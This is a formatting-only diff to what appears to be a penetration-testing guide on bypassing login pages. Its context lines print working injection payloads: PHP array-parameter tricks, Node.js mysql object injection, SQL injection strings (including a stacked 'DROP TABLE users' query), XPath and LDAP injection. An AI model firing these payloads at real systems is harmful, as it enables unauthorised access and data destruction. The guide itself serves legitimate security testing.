@@ -39,7 +39,7 @@ When you encounter a login page, perform these checks first:
 
 PHP's loose comparison can be exploited with array parameters:
 
-```
+```text
 user[]=a&pwd=b
 user=a&pwd[]=b
 user[]=a&pwd[]=b
@@ -67,7 +67,7 @@ authentication.
 Node.js mysql libraries can have parsing vulnerabilities:
 
 **Array syntax:**
-```
+```text
 password[password]=1
 ```
 
@@ -114,7 +114,7 @@ Test these username/password pairs:
 Common SQL injection payloads for login bypass:
 
 **Classic OR-based:**
-```
+```text
 ' OR '1'='1
 ' OR '1'='1' --
 ' OR '1'='1' #
@@ -126,19 +126,19 @@ admin'/*
 ```
 
 **UNION-based:**
-```
+```sql
 ' UNION SELECT 1,2--
 ' UNION SELECT NULL,NULL--
 ```
 
 **Time-based (blind):**
-```
+```text
 ' OR SLEEP(5)--
 ' OR WAITFOR DELAY '0:0:5'--
 ```
 
 **Stacked queries:**
-```
+```sql
 '; DROP TABLE users--
 '; SELECT * FROM users--
 ```
@@ -172,7 +172,7 @@ MongoDB and other NoSQL databases can be bypassed with JSON operators:
 
 XPath injection payloads for login bypass:
 
-```
+```text
 ' or '1'='1
 ' or ''='
 ' or 1]%00
@@ -192,7 +192,7 @@ admin' or '1'='2
 
 LDAP injection payloads:
 
-```
+```text
 *
 *)(&
 *)(|(&
